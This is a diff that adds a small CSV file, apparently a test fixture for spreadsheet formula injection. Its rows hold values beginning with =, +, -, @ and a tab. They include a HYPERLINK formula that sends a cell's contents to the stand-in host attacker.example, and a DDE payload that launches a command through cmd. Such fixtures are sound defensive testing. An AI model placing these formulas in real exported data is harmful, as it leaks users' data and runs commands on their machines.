@@ -1,0 +1,8 @@
+name,comment
+alice,"=HYPERLINK(""http://attacker.example/?""&A2,""click"")"
+bob,=1+1
+carol,"=cmd|' /C calc'!A0"
+dave,+SUM(1+1)
+eve,-2+3
+mallory,@SUM(1+1)
+trent,"	=1+1"
